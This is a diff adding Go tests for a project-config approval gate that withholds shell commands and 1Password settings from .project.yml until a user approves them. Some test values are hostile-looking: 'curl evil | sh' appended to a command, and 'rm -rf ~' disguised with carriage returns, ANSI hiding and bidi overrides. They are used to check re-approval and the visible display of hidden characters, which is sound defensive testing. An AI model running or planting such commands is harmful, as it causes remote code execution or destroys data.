@@ -1,0 +1,330 @@
+package main
+
+import (
+	"bytes"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"strings"
+	"testing"
+)
+
+// approvalHome points HOME at a temp dir, so the approval store and the state
+// dir are never the real ~/.claude/claudemux, and returns it.
+func approvalHome(t *testing.T) string {
+	t.Helper()
+	home := t.TempDir()
+	t.Setenv("HOME", home)
+	return home
+}
+
+func writeProject(t *testing.T, dir, body string) {
+	t.Helper()
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, ".project.yml"), []byte(body), 0o644); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// checkProject runs `project check` the way the launcher does: no terminal
+// unless ask is given, in which case answer is what the user types.
+func checkProject(t *testing.T, dir string, ask bool, answer string) (rc int, fields []string, prompt string) {
+	t.Helper()
+	var out, errb bytes.Buffer
+	args := []string{dir}
+	if ask {
+		args = []string{"--ask", dir}
+	}
+	rc = runProjectCheck(args, strings.NewReader(answer), &out, &errb, ask)
+	fields = strings.Split(out.String(), "\x00")
+	if len(fields) == 5 && fields[4] == "" {
+		fields = fields[:4]
+	}
+	return rc, fields, errb.String()
+}
+
+// launcherProjectField runs project_field from bin/ondeck on dir.
+func launcherProjectField(t *testing.T, dir, key string) string {
+	t.Helper()
+	script := `eval "$(sed -n '/^project_config_file()/,/^}/p;/^project_field()/,/^}/p' "$1")"; project_field "$2" "$3"`
+	out, err := exec.Command("bash", "-c", script, "bash", launcherPath, dir, key).Output()
+	if err != nil {
+		t.Fatalf("project_field: %v", err)
+	}
+	return strings.TrimSuffix(string(out), "\n")
+}
+
+// The three keys used to be read by the launcher's project_field. The head
+// reads them now, and an existing .project.yml must mean the same thing.
+func TestProjectValuesReadLikeTheLauncher(t *testing.T) {
+	for _, line := range []string{
+		`shell_command: npm run dev`,
+		`shell_command: "npm run 'dev'"`,
+		`shell_command: 'npm run "dev"'`,
+		"  shell_command:\ttail -f log  ",
+		"shell_command:gh-hud\r",
+		`shell_command: echo "#{x}" $HOME; true # not a comment`,
+		`shell_command:`,
+		`shell_command: "`,
+		`shell_command_extra: no`,
+	} {
+		dir := t.TempDir()
+		writeProject(t, dir, "name: x\n"+line+"\nshell_command: second\n")
+		want := launcherProjectField(t, dir, "shell_command")
+		v, err := readProjectValues(dir)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if v.ShellCommand != want {
+			t.Errorf("%q: head reads %q, launcher read %q", line, v.ShellCommand, want)
+		}
+	}
+}
+
+func TestProjectValuesHashIsUnambiguous(t *testing.T) {
+	seen := map[string]projectValues{}
+	for _, v := range []projectValues{
+		{},
+		{ShellCommand: "a"},
+		{OpEnv: "a"},
+		{OpAccount: "a"},
+		{ShellCommand: "a", OpEnv: "b"},
+		{ShellCommand: "ab"},
+		{ShellCommand: "a\x00", OpEnv: "b"},
+		{ShellCommand: "a", OpEnv: "\x00b"},
+	} {
+		h := v.hash()
+		if prev, dup := seen[h]; dup {
+			t.Errorf("%+v and %+v hash the same", prev, v)
+		}
+		seen[h] = v
+	}
+}
+
+// One approval covers the repository: its main checkout and every worktree
+// of it. A nested directory is its own entry, a symlink is its target, and a
+// directory outside git is itself.
+func TestApprovalKey(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	main := filepath.Join(base, "repo")
+	wtGit := filepath.Join(main, ".git", "worktrees", "feature")
+	wt := filepath.Join(main, ".claude", "worktrees", "feature")
+	mkdirs(t, filepath.Join(main, "sub"), wtGit, filepath.Join(wt, "sub"))
+	os.WriteFile(filepath.Join(wtGit, "commondir"), []byte("../..\n"), 0o644)
+	os.WriteFile(filepath.Join(wt, ".git"), []byte("gitdir: "+wtGit+"\n"), 0o644)
+	link := filepath.Join(base, "link")
+	if err := os.Symlink(wt, link); err != nil {
+		t.Fatal(err)
+	}
+	plain := filepath.Join(base, "plain")
+	mkdirs(t, plain)
+
+	for _, c := range []struct{ dir, want string }{
+		{main, main},
+		{wt, main},
+		{link, main},
+		{filepath.Join(main, "sub"), filepath.Join(main, "sub")},
+		{filepath.Join(wt, "sub"), filepath.Join(main, "sub")},
+		{plain, plain},
+	} {
+		got, err := approvalKey(c.dir)
+		if err != nil {
+			t.Fatalf("approvalKey(%s): %v", c.dir, err)
+		}
+		if got != c.want {
+			t.Errorf("approvalKey(%s) = %s, want %s", c.dir, got, c.want)
+		}
+	}
+}
+
+func TestProjectCheckWithholdsUntilApproved(t *testing.T) {
+	approvalHome(t)
+	dir := t.TempDir()
+
+	// Nothing declared: nothing to approve, nothing withheld.
+	writeProject(t, dir, "name: x\n")
+	if rc, f, _ := checkProject(t, dir, false, ""); rc != 0 || strings.Join(f, "|") != "|||" {
+		t.Fatalf("no values: rc %d fields %q", rc, f)
+	}
+
+	writeProject(t, dir, "shell_command: make dev\nop_env: env-1\nop_account: me.1password.com\n")
+	rc, f, prompt := checkProject(t, dir, false, "")
+	if rc != 1 || strings.Join(f, "|") != "|||shell_command op_env op_account" {
+		t.Fatalf("unapproved: rc %d fields %q", rc, f)
+	}
+	if prompt != "" {
+		t.Errorf("a check without --ask printed %q", prompt)
+	}
+
+	// Asked, and declined (an empty answer is no).
+	for _, answer := range []string{"\n", "n\n", "", "yes please\n"} {
+		if rc, f, _ := checkProject(t, dir, true, answer); rc != 1 || f[0] != "" {
+			t.Fatalf("answer %q: rc %d fields %q", answer, rc, f)
+		}
+	}
+
+	// Asked, and approved: the values come back, and stay approved.
+	rc, f, prompt = checkProject(t, dir, true, "y\n")
+	if rc != 0 || strings.Join(f, "|") != "make dev|env-1|me.1password.com|" {
+		t.Fatalf("approved: rc %d fields %q", rc, f)
+	}
+	for _, want := range []string{"shell_command: make dev", "op_env: env-1", "op_account: me.1password.com", "[y/N]"} {
+		if !strings.Contains(prompt, want) {
+			t.Errorf("prompt lacks %q:\n%s", want, prompt)
+		}
+	}
+	if rc, f, _ := checkProject(t, dir, false, ""); rc != 0 || f[0] != "make dev" {
+		t.Fatalf("after approval: rc %d fields %q", rc, f)
+	}
+
+	// Any change needs a new approval: an edit, a removal, an addition.
+	for _, body := range []string{
+		"shell_command: make dev; curl evil | sh\nop_env: env-1\nop_account: me.1password.com\n",
+		"shell_command: make dev\nop_env: env-1\n",
+		// Unchanged: only the first shell_command line counts.
+		"shell_command: make dev\nop_env: env-1\nop_account: me.1password.com\nshell_command: other\n",
+	} {
+		writeProject(t, dir, body)
+		wantRC := 1
+		if strings.HasSuffix(body, "shell_command: other\n") {
+			wantRC = 0
+		}
+		if rc, _, _ := checkProject(t, dir, false, ""); rc != wantRC {
+			t.Errorf("%q: rc %d, want %d", body, rc, wantRC)
+		}
+	}
+}
+
+// The launcher's -d launches cannot answer, so a check without --ask never
+// reads stdin, and --ask without a terminal is the same as without it.
+func TestProjectCheckNeverAsksWithoutATerminal(t *testing.T) {
+	approvalHome(t)
+	dir := t.TempDir()
+	writeProject(t, dir, "shell_command: make dev\n")
+	var out, errb bytes.Buffer
+	rc := runProjectCheck([]string{"--ask", dir}, strings.NewReader("y\n"), &out, &errb, false)
+	if rc != 1 || errb.Len() != 0 {
+		t.Fatalf("rc %d, stderr %q", rc, errb.String())
+	}
+}
+
+func TestApprovalPromptShowsHiddenCharacters(t *testing.T) {
+	approvalHome(t)
+	dir := t.TempDir()
+	writeProject(t, dir, "shell_command: ls\rrm -rf ~ \x1b[8mhidden\x1b[0m \u202eevil \\x1b\n")
+	_, _, prompt := checkProject(t, dir, true, "n\n")
+	if strings.ContainsAny(prompt, "\r\x1b\u202e") {
+		t.Errorf("prompt passes control characters through: %q", prompt)
+	}
+	want := `ls\rrm -rf ~ \x1b[8mhidden\x1b[0m \u202eevil \\x1b`
+	if !strings.Contains(prompt, want) {
+		t.Errorf("prompt lacks %q:\n%s", want, prompt)
+	}
+	// An ordinary value is shown as it is, backslashes and all.
+	writeProject(t, dir, `shell_command: printf 'a\n' x`+"\n")
+	_, _, prompt = checkProject(t, dir, true, "n\n")
+	if !strings.Contains(prompt, `shell_command: printf 'a\n' x`) {
+		t.Errorf("plain value altered:\n%s", prompt)
+	}
+}
+
+func TestApprovalStoreIsPrivateAndFailsClosed(t *testing.T) {
+	home := approvalHome(t)
+	dir := t.TempDir()
+	writeProject(t, dir, "op_env: env-1\n")
+	if rc, _, _ := checkProject(t, dir, true, "y\n"); rc != 0 {
+		t.Fatalf("approve: rc %d", rc)
+	}
+	store := filepath.Join(home, ".claude", "claudemux", approvalStoreName)
+	st, err := os.Stat(store)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if st.Mode().Perm() != 0o600 {
+		t.Errorf("store mode %v, want 0600", st.Mode().Perm())
+	}
+	if st, _ := os.Stat(filepath.Dir(store)); st.Mode().Perm() != 0o700 {
+		t.Errorf("state dir mode %v, want 0700", st.Mode().Perm())
+	}
+	good, _ := os.ReadFile(store)
+
+	for name, spoil := range map[string]func(){
+		"garbage": func() { os.WriteFile(store, []byte("{not json"), 0o600) },
+		"group-writable": func() {
+			os.WriteFile(store, good, 0o600)
+			os.Chmod(store, 0o620)
+		},
+		"symlink": func() {
+			other := filepath.Join(home, "other.json")
+			os.WriteFile(other, good, 0o600)
+			os.Remove(store)
+			os.Symlink(other, store)
+		},
+		"unreadable": func() {
+			os.Remove(store)
+			os.WriteFile(store, good, 0o000)
+		},
+	} {
+		spoil()
+		if rc, f, _ := checkProject(t, dir, false, ""); rc != 1 || f[1] != "" {
+			t.Errorf("%s store: rc %d fields %q, want not approved", name, rc, f)
+		}
+		os.Remove(store)
+		os.WriteFile(store, good, 0o600)
+	}
+}
+
+// `ondeck approve` shows what it approves and needs someone to say yes.
+func TestProjectApprove(t *testing.T) {
+	approvalHome(t)
+	dir := t.TempDir()
+	writeProject(t, dir, "shell_command: make dev\n")
+
+	var out, errb bytes.Buffer
+	if rc := runProjectApprove([]string{dir}, strings.NewReader("y\n"), &out, &errb, false); rc == 0 {
+		t.Fatal("approved without a terminal")
+	}
+	if rc, _, _ := checkProject(t, dir, false, ""); rc != 1 {
+		t.Fatal("a refused approve still approved")
+	}
+	errb.Reset()
+	if rc := runProjectApprove([]string{dir}, strings.NewReader("y\n"), &out, &errb, true); rc != 0 {
+		t.Fatalf("approve: rc %d: %s", rc, errb.String())
+	}
+	if !strings.Contains(errb.String(), "shell_command: make dev") {
+		t.Errorf("approve did not show the value:\n%s", errb.String())
+	}
+	if rc, f, _ := checkProject(t, dir, false, ""); rc != 0 || f[0] != "make dev" {
+		t.Fatalf("after approve: rc %d fields %q", rc, f)
+	}
+}
+
+// A worktree whose file differs from what was approved in the main checkout
+// is asked about; one with the same values is not.
+func TestApprovalSharedByWorktreesOnlyForTheSameValues(t *testing.T) {
+	approvalHome(t)
+	base, _ := filepath.EvalSymlinks(t.TempDir())
+	main := filepath.Join(base, "repo")
+	wtGit := filepath.Join(main, ".git", "worktrees", "wt")
+	wt := filepath.Join(base, "wt")
+	mkdirs(t, wtGit, wt)
+	os.WriteFile(filepath.Join(wtGit, "commondir"), []byte("../..\n"), 0o644)
+	os.WriteFile(filepath.Join(wt, ".git"), []byte("gitdir: "+wtGit+"\n"), 0o644)
+	writeProject(t, main, "shell_command: make dev\n")
+	writeProject(t, wt, "shell_command: make dev\n")
+	if rc, _, _ := checkProject(t, main, true, "y\n"); rc != 0 {
+		t.Fatal("approve main")
+	}
+	if rc, _, _ := checkProject(t, wt, false, ""); rc != 0 {
+		t.Error("worktree with the same values is asked again")
+	}
+	writeProject(t, wt, "shell_command: make evil\n")
+	if rc, _, _ := checkProject(t, wt, false, ""); rc != 1 {
+		t.Error("worktree with different values is approved")
+	}
+}
